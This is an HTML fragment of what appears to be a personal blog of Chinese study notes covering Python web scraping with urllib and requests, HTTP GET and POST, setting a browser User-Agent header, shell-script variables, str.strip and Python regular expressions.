+<img src="/2026/12/05/mysql-1/image-20261207163647921.png" alt="image-20261207163647921" style="zoom:50%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261207164150540.png" alt="image-20261207164150540" style="zoom:25%;" />
+
+
+
+<img src="/2026/12/05/mysql-1/image-20261207171329428.png" alt="image-20261207171329428" style="zoom:25%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261207171218717.png" alt="image-20261207171218717" style="zoom:33%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261207171621839.png" alt="image-20261207171621839" style="zoom:50%;" />
+
+<img src="/2026/12/05/mysql-1/image-20261207171833044.png" alt="image-20261207171833044" style="zoom:50%;" />
+
+<p><img src="/2026/12/05/mysql-1/image-20261207172300968.png" alt="image-20261207172300968"></p>
+<img src="/2026/12/05/mysql-1/image-20261207172519897.png" alt="image-20261207172519897" style="zoom:50%;" />
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://wangxinyi137.github.io/2026/12/05/mysql-1/" data-id="cmxerdaqx0000j08fg4y35788" data-title="mysql.1" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-计算机学习第11章" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/05/%E8%AE%A1%E7%AE%97%E6%9C%BA%E5%AD%A6%E4%B9%A0%E7%AC%AC11%E7%AB%A0/" class="article-date">
+  <time class="dt-published" datetime="2026-12-05T01:27:41.000Z" itemprop="datePublished">2026-12-05</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/05/%E8%AE%A1%E7%AE%97%E6%9C%BA%E5%AD%A6%E4%B9%A0%E7%AC%AC11%E7%AB%A0/">计算机学习第11章</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <p>爬虫学习：通过编写程序来获取到互联网上的资源</p>
+<p>需求：用程序模拟浏览器，输入一个网址，从该网址中获取到内容和资源</p>
+<p>例子1：打开网址</p>
+<p>#从网址有关的库中找到request相关的库，request里有一个urlopen</p>
+<p>打开一个网址得到一个相应</p>
+<p>得到的响应不知有网址还有其他像响应头等等而我们只是想要内容主体，用resp.read()来获取内容主体</p>
+<p>但是我们还要把字节转化成字符串用decode具体解码成什么要看这串字节</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205095758653.png" alt="image-20261205095758653" style="zoom:25%;" />
+
+<img src="/2026/12/05/计算机学习第11章/image-20261205095849342.png" alt="image-20261205095849342" style="zoom:25%;" />
+
+<img src="/2026/12/05/计算机学习第11章/image-20261205100001024.png" alt="image-20261205100001024" style="zoom:25%;" />
+
+<p>想得到更简洁明了的信息将解码后的内容保存如上</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205100140704.png" alt="image-20261205100140704" style="zoom:25%;" />
+
+<p>得到百度页面</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205100218860.png" alt="image-20261205100218860" style="zoom:25%;" />
+
+
+
+
+
+<p>对比两种不同打开百度的方式</p>
+<p>这个网页的本质其实就是我们保存后的那串字符串</p>
+<p>浏览器收索的本质：我们输入网址后，浏览器返回其源代码，之后浏览器后台将这串源代码运行后得到我们的页面</p>
+<ol>
+<li><strong><code>from urllib.request import urlopen</code></strong><code>urllib.request</code> 是 Python 内置、不需要额外 pip 安装的网络请求模块；<code>urlopen</code> 是用来发起简单网络请求、拿到服务器响应的函数<a target="_blank" rel="noopener" href="https://docs.python.org/zh-cn/3.13/library/urllib.request.html?f_link_type=f_linkinlinenote&flow_extra=eyJpbmxpbmVfZGlzcGxheV9wb3NpdGlvbiI6MCwiZG9jX3Bvc2l0aW9uIjowLCJkb2NfaWQiOiJiZTM5MTc4M2IzZDRjZTJhLTE0NjQ0MmYyZTc2YWMzZmQifQ==">Python</a>。</li>
+<li><strong><code>url = &quot;http://www.baidu.com&quot;</code></strong> 定义目标网址。 补充：现在百度会自动把 <code>http</code> 重定向到 <code>https</code>，<code>urlopen</code> 默认可以跟随重定向，但网络环境、证书问题有可能报错。</li>
+<li><strong><code>resp = urlopen(url)</code></strong> 向这个 url 发起 GET 请求，返回一个响应对象 <code>resp</code>。这个对象包含服务器返回的原始二进制数据、响应头、状态信息等。</li>
+<li><code>with open(&quot;mybaidu.html&quot;, mode=&quot;w&quot;) as f:</code><ul>
+<li><code>with open(...)</code>：上下文管理器，自动帮你关闭文件，不用手动写 <code>f.close()</code>，不容易资源泄漏。</li>
+<li><code>&quot;mybaidu.html&quot;</code>：生成的文件名，保存在代码运行的当前文件夹。</li>
+<li><code>mode=&quot;w&quot;</code>：<strong>写模式</strong>，文件不存在就新建；文件已经存在就清空原有内容再写入。</li>
+<li><code>as f</code>：把文件句柄命名为 <code>f</code>。</li>
+</ul>
+</li>
+<li><code>f.write(resp.read().decode(&quot;utf-8&quot;))</code><ul>
+<li><code>resp.read()</code>：一次性读取响应里全部内容，返回 <code>bytes</code> 字节串（网络传输都是二进制）<a target="_blank" rel="noopener" href="https://docs.python.org/3.14/library/urllib.request.html?f_link_type=f_linkinlinenote&flow_extra=eyJpbmxpbmVfZGlzcGxheV9wb3NpdGlvbiI6MCwiZG9jX3Bvc2l0aW9uIjowLCJkb2NfaWQiOiJmZGJjM2RkNGJkZjYyOGVjLTE1ZjQ3MGM0ZmExZmVjMWIifQ==">Python</a>。</li>
+<li><code>.decode(&quot;utf-8&quot;)</code>：把二进制字节按照 utf-8 解码成 Python 字符串。</li>
+<li><code>f.write(字符串)</code>：把解码后的网页源代码写入 <code>mybaidu.html</code>。</li>
+</ul>
+</li>
+</ol>
+<img src="/2026/12/05/计算机学习第11章/image-20261205104731475.png" alt="image-20261205104731475" style="zoom:50%;" />
+
+
+
+
+
+<p>普通网站正常请求思路：</p>
+<p><img src="/2026/12/05/%E8%AE%A1%E7%AE%97%E6%9C%BA%E5%AD%A6%E4%B9%A0%E7%AC%AC11%E7%AB%A0/image-20261205105209239.png" alt="image-20261205105209239"></p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205105354282.png" alt="image-20261205105354282" style="zoom:25%;" />
+
+<p>客户端渲染：</p>
+<p>服务器端渲染：</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205110741545.png" alt="image-20261205110741545" style="zoom:25%;" />
+
+<img src="/2026/12/05/计算机学习第11章/image-20261205110828819.png" alt="image-20261205110828819" style="zoom:25%;" />
+
+<p>HTTP协议：</p>
+<p>html是超文本标记语言</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205112130911.png" alt="image-20261205112130911" style="zoom:25%;" />
+
+<ol>
+<li>GET<br>• 作用：获取数据（查）<br>• 特点：<br>◦ 参数拼在 URL 地址后面（?name&#x3D;xxx&amp;age&#x3D;18）<br>◦ 一般没有请求体<br>◦ 可以被缓存、浏览器历史会记录这条地址<br>◦ 适合查询、打开网页，就是你刚才爬百度用的方式<br>• 例子：在百度搜索，搜索词就拼在网址上<br>注意：不是绝对不能带请求体，规范上 GET 不建议放请求体。</li>
+<li>POST<br>• 作用：提交数据（增）<br>• 特点：<br>◦ 数据放在【请求体】里面，不在网址上<br>◦ 不会默认缓存，地址栏看不到提交内容<br>◦ 常用于登录、发评论、上传表单、提交接口<br>• 例子：登录页面提交账号密码，大多是 POST</li>
+</ol>
+<img src="/2026/12/05/计算机学习第11章/image-20261205142934511.png" alt="image-20261205142934511" style="zoom:25%;" />
+
+<p>user-agent:使用的浏览器</p>
+<p>在浏览器地址栏里的链接一定是get请求</p>
+<p>request应用：</p>
+<p>错误1.</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205151244498.png" alt="image-20261205151244498" style="zoom:25%;" />
+
+<p>代码语法本身没有报错，requests 也正常发请求了；但是搜狗识别出来你是 Python 爬虫，返回了一段 JS 校验脚本，不是正常搜索结果页面。requests<code>默认</code>User-Agent<code>是</code>python-requests&#x2F;xxx&#96;，网站一眼就能认出这不是浏览器，触发基础反爬，返回校验 JS 页面，也就是你控制台打印出来那一段。所以我们需要把爬虫伪装得更像浏览器，所以我们要找到请求头所以我们要抓包找到header</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205153629032.png" alt="image-20261205153629032" style="zoom:25%;" />
+
+<p>成功发出请求并得到响应（200)，但是我们主要是想拿到响应的内容所以用resp.xxx</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205154556605.png" alt="image-20261205154556605" style="zoom:25%;" />
+
+<p>.txt 查看原页代码</p>
+<p>完整代码：<img src="/2026/12/05/计算机学习第11章/image-20261205155843333.png" alt="image-20261205155843333" style="zoom:25%;" /></p>
+<p>（headers 是 requests.get() 的可选参数，类型是字典，作用是发给服务器的「请求头」。<br>基础写法：<br>headers &#x3D; {  “User-Agent”: “Mozilla&#x2F;5.0 (Windows NT 10.0; Win64; x64) Chrome&#x2F;120.0.0.0 Safari&#x2F;537.36”}<br>resp &#x3D; requests.get(url, headers&#x3D;headers)<br>￼浏览器访问网页时，会自动带上一堆头；requests 默认自带的头很简单：User-Agent: python-requests&#x2F;xxx，很多网站一眼识别是爬虫，直接返回校验页、拒绝访问。）</p>
+<p>与下面这个代码对比用了requests后明显更加简洁</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205100001024.png" alt="image-20261205100001024" style="zoom:25%;" />
+
+<p>post请求方式不能直接在url里添加参数，get可以</p>
+<p>data 是 requests.post() 的常用参数，用来放表单格式（application&#x2F;x-www-form-urlencoded）的数据。<br>基础用法：<br>import<br> requests</p>
+<p>url<br>&#x3D; “xxx&#x2F;login”<br>data<br>&#x3D; {<br>    “username”: “test”,<br>    “password”: “123456”<br>}<br>resp<br>&#x3D; requests.post(url, data&#x3D;data)<br>￼• data 接收字典、元组列表、字符串<br>• 不传 data 时，POST 请求体是空的<br>• 它会自动帮你把字典转成 key1&#x3D;val1&amp;key2&#x3D;val2 这种表单串，同时默认带上请求头：Content-Type: application&#x2F;x-www-form-urlencoded</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205162641483.png" alt="image-20261205162641483" style="zoom:50%;" />
+
+<p>真实情景下是以这样的方式发送参数的：</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205162532654.png" alt="image-20261205162532654" style="zoom:50%;" />
+
+<p>具体操作过程：</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205163359957.png" alt="image-20261205163359957" style="zoom:25%;" />
+
+<p>从这里可以得到访问的网址url，请求方式：</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205164031117.png" alt="image-20261205164031117" style="zoom:50%;" />
+
+<p>看fromdata，post与get传参方式不同：</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205164819839.png" alt="image-20261205164819839" style="zoom:50%;" />
+
+<p>例子三：</p>
+<p>xhl用来发送第二次请求（能看到完整内容）</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205193131280.png" alt="image-20261205193131280" style="zoom:25%;" />
+
+
+
+<p>在all里面看到的就是骨架</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205193346111.png" alt="image-20261205193346111" style="zoom:25%;" />
+
+<p>url中？前面的是url后面的是参数</p>
+<p><img src="/2026/12/05/%E8%AE%A1%E7%AE%97%E6%9C%BA%E5%AD%A6%E4%B9%A0%E7%AC%AC11%E7%AB%A0/image-20261205171736277.png" alt="image-20261205171736277"></p>
+<p>post参数query string</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205171939226.png" alt="image-20261205171939226" style="zoom:50%;" />
+
+<p>当get请求参数特别长时考虑重新封装参数</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205191215642.png" alt="image-20261205191215642" style="zoom:25%;" />
+
+
+
+
+
+<p>解题过程：</p>
+<img src="/2026/12/05/计算机学习第11章/image-20261205191737324.png" alt="image-20261205191737324" style="zoom:25%;" />
+
+<img src="/2026/12/05/计算机学习第11章/image-20261205191808715.png" alt="image-20261205191808715" style="zoom:25%;" />
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://wangxinyi137.github.io/2026/12/05/%E8%AE%A1%E7%AE%97%E6%9C%BA%E5%AD%A6%E4%B9%A0%E7%AC%AC11%E7%AB%A0/" data-id="cmxerdar7000ij08ff07hhklj" data-title="计算机学习第11章" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-计算机网络学习第十章" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/03/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%AC%E5%8D%81%E7%AB%A0/" class="article-date">
+  <time class="dt-published" datetime="2026-12-03T13:37:19.000Z" itemprop="datePublished">2026-12-03</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/03/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%AC%E5%8D%81%E7%AB%A0/">计算机网络学习第十章</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <img src="/2026/12/03/计算机网络学习第十章/image-20261203214058890.png" alt="image-20261203214058890" style="zoom:25%;" />
+
+<img src="/2026/12/03/计算机网络学习第十章/image-20261203214136287.png" alt="image-20261203214136287" style="zoom:25%;" />
+
+<p>执行脚本文件的三种方法：</p>
+<img src="/2026/12/03/计算机网络学习第十章/image-20261203215812113.png" alt="image-20261203215812113" style="zoom:25%;" />
+
+<img src="/2026/12/03/计算机网络学习第十章/image-20261203215944038.png" alt="image-20261203215944038" style="zoom:25%;" />
+
+<p>写相对路径绝对路径都可以</p>
+<img src="/2026/12/03/计算机网络学习第十章/image-20261203220128588.png" alt="image-20261203220128588" style="zoom:25%;" />
+
+<img src="/2026/12/03/计算机网络学习第十章/image-20261203220427049.png" alt="image-20261203220427049" style="zoom:25%;" />
+
+
+
+<img src="/2026/12/03/计算机网络学习第十章/image-20261203220746254.png" alt="image-20261203220746254" style="zoom:33%;" />
+
+
+
+<p>多命令处理：</p>
+<img src="/2026/12/03/计算机网络学习第十章/image-20261203221619569.png" alt="image-20261203221619569" style="zoom:25%;" />
+
+<img src="/2026/12/03/计算机网络学习第十章/image-20261203221410699.png" alt="image-20261203221410699" style="zoom:25%;" />
+
+<img src="/2026/12/03/计算机网络学习第十章/image-20261203222846147.png" alt="image-20261203222846147" style="zoom:25%;" />
+
+<p>变量的增删改查：</p>
+<img src="/2026/12/03/计算机网络学习第十章/image-20261203223308135.png" alt="image-20261203223308135" style="zoom:25%;" />
+
+<p>自定义的只读变量：变量设置值后不可以更改</p>
+<p>语法：<img src="/2026/12/03/计算机网络学习第十章/image-20261204091745162.png" alt="image-20261204091745162" style="zoom:25%;" /></p>
+<p>例子;</p>
+<img src="/2026/12/03/计算机网络学习第十章/image-20261204091550709.png" alt="image-20261204091550709" style="zoom:25%;" />
+
+<p>父子shell环境;有两个shell脚本A.sh和B.sh，如果在A.sh脚本文件中执行了B.sh脚本文件那么A.sh就是父shell环境，B.sh就是子shell环境</p>
+<img src="/2026/12/03/计算机网络学习第十章/image-20261204094006876.png" alt="image-20261204094006876" style="zoom:25%;" />
+
+<img src="/2026/12/03/计算机网络学习第十章/image-20261204094209191.png" alt="image-20261204094209191" style="zoom:25%;" />
+
+<p>读取不到局部变量：</p>
+<img src="/2026/12/03/计算机网络学习第十章/image-20261204094310753.png" alt="image-20261204094310753" style="zoom:25%;" />
+
+<p>必须设为全局变量才能被读到</p>
+<img src="/2026/12/03/计算机网络学习第十章/image-20261204094450573.png" alt="image-20261204094450573" style="zoom:25%;" />
+
+<img src="/2026/12/03/计算机网络学习第十章/image-20261204094517317.png" alt="image-20261204094517317" style="zoom:25%;" />
+
+<p>但是这个全局变量只能在demo2.sh和demo3.sh中使用</p>
+<p>即:在哪里设置的就在那里用设为父子了则在这两个中都能用</p>
+<img src="/2026/12/03/计算机网络学习第十章/image-20261204094804653.png" alt="image-20261204094804653" style="zoom:25%;" />
+
+<p>小结;<img src="/2026/12/03/计算机网络学习第十章/image-20261204095007193.png" alt="image-20261204095007193" style="zoom:50%;" /></p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://wangxinyi137.github.io/2026/12/03/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%AC%E5%8D%81%E7%AB%A0/" data-id="cmxerdar5000cj08fh8hq6bvj" data-title="计算机网络学习第十章" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-day9" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/03/day9/" class="article-date">
+  <time class="dt-published" datetime="2026-12-03T13:35:35.000Z" itemprop="datePublished">2026-12-03</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/03/day9/">day9</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://wangxinyi137.github.io/2026/12/03/day9/" data-id="cmxerdar10003j08f3t0v91t9" data-title="day9" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-计算机网络学习笔记-第八章" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/03/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E5%85%AB%E7%AB%A0/" class="article-date">
+  <time class="dt-published" datetime="2026-12-03T01:48:39.000Z" itemprop="datePublished">2026-12-03</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/03/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E5%85%AB%E7%AB%A0/">计算机网络学习笔记-第八章</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <ol>
+<li></li>
+</ol>
+<p>str.strip() 语法：s.strip([chars]) 不传参数：默认删除空白符：空格 、换行 \n、制表符 \t、回车 \r 等 例子：s &#x3D; “abbaPYTHONba”<br>print(s.strip(“ab”)) 输出：PYTHON 解释：开头的a、b都删，结尾的b、a都删；遇到不在集合里的字符立刻停止</p>
+<p><code>strip(&quot;-+&quot;)</code> 的意思是：<strong>只要两头的字符是 <code>-</code> 或者 <code>+</code>，就删掉</strong>，不是找连续的 <code>&quot;--&quot;</code> 或者 <code>&quot;+++&quot;</code> 整体删掉</p>
+<p> 重要区分配套函数</p>
+<ul>
+<li><code>lstrip(chars)</code>：只删<strong>左边（开头）</strong></li>
+<li><code>rstrip(chars)</code>：只删<strong>右边（结尾）</strong></li>
+</ul>
+<ol start="2">
+<li></li>
+</ol>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://wangxinyi137.github.io/2026/12/03/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E5%85%AB%E7%AB%A0/" data-id="cmxerdar5000aj08fg13g56ce" data-title="计算机网络学习笔记-第八章" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-计算机网络学习笔记-第九章" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/03/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B9%9D%E7%AB%A0/" class="article-date">
+  <time class="dt-published" datetime="2026-12-03T01:14:35.000Z" itemprop="datePublished">2026-12-03</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/03/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B9%9D%E7%AB%A0/">计算机网络学习笔记-第九章</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <p>Python 正则表达式：正则就是一套 “文字匹配模板”，用来在一大段文本里找符合规则的字符串，也可以替换、拆分文字</p>
+<p>方括号 []：自选字符集合<br>[abc]：匹配 a、b、c 其中任意一个<br>[0-5]：0～5 的数字<br>[a-z]：小写字母<br>[A-Za-z]：大小写字母<br>[^0-9]：在 [] 里开头写 ^ 代表取反：不是数字</p>
+<p>数量限定（控制前面这个字符重复多少次）<br>**：前面的东西，出现 0 次或者多次（可有可无，随便多）<br>+：前面的东西，至少出现 1 次<br>?：前面的东西，出现 0 次或 1 次（可选）<br>{n}：正好 n 次<br>{n,}:至少 n 次<br>{n,m}:n～m 次<br>区分贪婪和非贪婪：<br>默认 .<em>、.+ 是贪婪：尽可能抓最长一段；<br>加问号变成 .</em>?、.+?，变成非贪婪：抓到第一个符合条件就停下</p>
+<p>r”内容”&#96; 代表：让 Python 不要处理里面的反斜杠，原样交给正则引擎</p>
+<p>正则里面这些符号有特殊含义：<br>. * + ? ( ) [ ] { } | \ ^ $<br>如果你就是想匹配这个字符本身，就要在正则里给它加 \ 转义。<br>例子：<br>• . 默认：匹配任意字符；. 才代表文字小数点<br>• ( 默认：开启分组；( 才代表字面左括号<br>• * 默认：量词；* 才代表星号文字</p>
+<p>不用 r”” 的情况下，要写两个反斜杠</p>
+<p>位置标记（不占用字符，只标记位置）</p>
+<ul>
+<li><code>^</code>：字符串<strong>开头</strong>（不在方括号里的时候）</li>
+<li><code>$</code>：字符串<strong>结尾</strong></li>
+<li><code>\b</code>：单词边界，单词和空格 &#x2F; 符号之间的位置</li>
+</ul>
+<p>A|B&#96;：A 或者 B，满足其中一个就行</p>
+<p>() 分组：</p>
+<ol>
+<li>把一部分正则打包，方便给数量符控制；</li>
+<li>提取这一小段匹配内容；</li>
+<li>后面可以用 <code>\1</code> 引用第一组</li>
+</ol>
+<p>re.search 不会直接给你字符串，返回一个匹配对象：<br>ret &#x3D; re.search(r”\d+”, “abc123def”)<br>if ret:<br>    print(ret.group())   # 拿到匹配到的完整内容<br>    print(ret.start())   # 起始下标<br>    print(ret.end())     # 结束下标<br>￼如果写了多个括号分组：ret.group(1) 获取第一组、group(2) 第二组。</p>
+<p>修饰符（flags）</p>
+<p>放在函数最后一个参数，用来改规则：</p>
+<ul>
+<li><code>re.I</code> &#x2F; <code>re.IGNORECASE</code>：忽略大小写</li>
+<li><code>re.S</code> &#x2F; <code>re.DOTALL</code>：让 <code>.</code> 可以匹配换行符（多行文本抓取常用）</li>
+<li><code>re.M</code> &#x2F; <code>re.MULTILINE</code>：让 <code>^</code> 和 <code>$</code> 按每一行的开头结尾生效</li>
+</ul>
+<p>a?&#96;：a 出现 0 或 1 次</p>
+<p>.*?&#96;：改成非贪婪匹配</p>
+<p>正则分组 ():</p>
+<p>一、基础作用 1：把多个字符当成一个整体，给量词控制<br>如果不加括号，量词只作用在它紧挨着的那一个字符。<br>import<br> re</p>
+<p>如果不加括号，量词只作用在它紧挨着的那一个字符</p>
+<p>print(re.findall(r”ab+”, “ab abbb a”))  # [‘ab’, ‘abbb’]</p>
+<p>加括号：(ab) 变成一个整体，+ 控制整个 ab</p>
+<p>print(re.findall(r”(ab)+”, “ab abab abbb”))  # [‘ab’, ‘ab’]<br>￼(ab)+ 的含义：ab 这个整体重复 1 次或多次，可以匹配 ab、abab、ababab</p>
+<p>基础作用 2：捕获分组（最常用）<br>() 默认是捕获分组：匹配成功之后，会单独保存括号里面匹配到的内容，后面可以拿出来。<br>配合 search<br>search 返回匹配对象，用 .group(n) 获取：<br>• .group() &#x2F; .group(0)：完整匹配到的全部内容<br>• .group(1)：第 1 个括号捕获的内容<br>• .group(2)：第 2 个括号捕获的内容<br>s &#x3D; “name:alice,age:20”<br>res &#x3D; re.search(r”name:(\w+),age:(\d+)”, s)<br>print(res.group(0))   # name:alice,age:20 完整匹配<br>print(res.group(1))   # alice 第一组<br>print(res.group(2))   # 20 第二组<br>￼<br>配合 findall<br>findall 规则：<br>• 没有分组：返回全部完整匹配字符串<br>• 有捕获分组：优先返回分组里面的内容<br>◦ 单个捕获分组：列表里面是每组捕获的字符串<br>◦ 多个捕获分组：列表里面是一个个元组，每个元组存放各组内容<br>￼<br>单个捕获分组</p>
+<p>print(re.findall(r”name:(\w+)”, “name:alice name:bob”))</p>
+<p>[‘alice’, ‘bob’]</p>
+<p>两个捕获分组</p>
+<p>print(re.findall(r”name:(\w+),age:(\d+)”, “name:alice,age:20 name:bob,age:18”))</p>
+<p>[(‘alice’, ‘20’), (‘bob’, ‘18’)]</p>
+<p>import re<br>s &#x3D; “cat dog cat dog”<br>res &#x3D; re.search(r”(\w+) (\w+) \1 \2”, s)<br>print(res.group())</p>
+<p>输出：cat dog cat dog</p>
+<p>print(res.group(1), res.group(2))</p>
+<p>输出：cat dog</p>
+<p>详细解析：</p>
+<p> (\w+)  ①：第 1 捕获分组， \w+  匹配连续单词字符，这里抓到  cat </p>
+<ul>
+<li>空格：字面空格</li>
+<li>(\w+)  ②：第 2 捕获分组，抓到  dog </li>
+<li>空格</li>
+<li>\1 ：反向引用，代表【第 1 分组之前抓到的原文】→  cat </li>
+<li>空格</li>
+<li>\2 ：反向引用，代表【第 2 分组之前抓到的原文】→  dog</li>
+</ul>
+<p>所以整条正则要求的结构就是：<br> 【单词1】 【单词2】 【和单词1一模一样】 【和单词2一模一样】 </p>
+<p>在字符串  cat dog cat dog  里刚好满足。</p>
+<p>两个 group 的区别</p>
+<ul>
+<li>res.group() ：完整匹配到的全部内容 →  cat dog cat dog </li>
+<li>res.group(1) ：只拿第 1 个括号捕获的内容 →  cat </li>
+<li>res.group(2) ：只拿第 2 个括号捕获的内容 →  dog</li>
+</ul>
+<p>分组嵌套：</p>
+<p>分组可以嵌套，编号规则：<strong>按左括号出现的先后顺序编号</strong></p>
+<p>re.match() </p>
+<p>一句话：<br> re.match(pattern, string)  只从字符串的开头位置尝试匹配，开头不满足直接匹配失败，不会往后搜。<br>对比： re.search()  是在整个字符串里面到处找，找到第一个符合的就返回。</p>
+<p>基础语法：</p>
+<p>import re<br>res &#x3D; re.match(正则, 待匹配字符串)</p>
+<ul>
+<li>匹配成功：返回匹配对象，可以用  .group()  拿结果</li>
+<li>匹配失败：得到  None ，直接  .group()  会报错</li>
+</ul>
+<p>例子1：</p>
+<p>import re<br>s &#x3D; “hello world”<br>res &#x3D; re.match(r”hello”, s)<br>print(res.group())   # hello，开头就是 hello，匹配成功</p>
+<p>res &#x3D; re.match(r”world”, s)<br>print(res)  # None！world 在后面，不在开头，match 不往后找</p>
+<p>例子2 带分组</p>
+<p>import re<br>s &#x3D; “cat dog”<br>res &#x3D; re.match(r”(\w+) (\w+)”, s)<br>print(res.group())    # cat dog<br>print(res.group(1))   # cat<br>print(res.group(2))   # dog</p>
+<p>例子3 </p>
+<p>s &#x3D; “abc123”<br>res &#x3D; re.match(r”123”, s)<br>print(res) # None</p>
+<p> 123  在中间， match  不扫描后面。</p>
+<p>注意：match  适合校验：比如字符串必须以指定内容开头（校验协议、手机号前缀等）</p>
+<p>re.search：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">re.search(pattern, string, flags=0)</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><code>pattern</code>：正则模板，推荐 <code>r&quot;&quot;</code> 原始字符串</li>
+<li><code>string</code>：要被搜索的文本</li>
+<li><code>flags</code>：修饰符，可选（<code>re.I</code>、<code>re.S</code> 等）</li>
+</ul>
+<p>返回值判断（非常重要）</p>
+<ul>
+<li>匹配成功 → <code>re.Match</code> 对象</li>
+<li>匹配失败 → <code>None</code></li>
+<li><code>None</code> 在 if 判断里是假，所以一定要判空，直接 <code>.group()</code> 会报错</li>
+</ul>
+<p>示例：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">import re</span><br><span class="line">text = &quot;hello 123 world 456&quot;</span><br><span class="line">m = re.search(r&quot;\d+&quot;, text)</span><br><span class="line">if m:</span><br><span class="line">    print(&quot;匹配到了&quot;)</span><br><span class="line">else:</span><br><span class="line">    print(&quot;没有匹配&quot;)</span><br></pre></td></tr></table></figure>
+
+<p>拿内容、位置：</p>
